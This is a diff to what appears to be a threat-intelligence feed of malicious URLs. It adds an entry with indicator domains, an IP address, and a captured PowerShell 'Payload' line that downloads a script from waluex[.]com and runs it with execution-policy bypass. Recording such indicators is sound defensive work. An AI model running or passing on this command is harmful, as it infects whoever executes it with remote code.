@@ -1,5 +1,26 @@
 [
   {
+    "UrlDomain": "lauramarrone.ar",
+    "DeliveryUrl": [
+      "sentrydb.org",
+      "waluex.com"
+    ],
+    "PayloadUrl": [
+      "https://waluex.com/zvjliP0",
+      "https://platform.twitter.com/jot.html"
+    ],
+    "IP": [
+      "144.217.61.179"
+    ],
+    "Related": [],
+    "Payload": "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/zvjliP0';powershell -ep bypass -File $fl\"",
+    "ResolvedDownloadUrl": [
+      "https://waluex.com/zvjliP0"
+    ],
+    "ReportId": "cmxmg7sun040s0omlry7stkty",
+    "ScannedAt": "2026-12-13T23:02:00.700000+00:00"
+  },
+  {
     "UrlDomain": "sureshot.com.au",
     "DeliveryUrl": [
       "api-com.cfd"
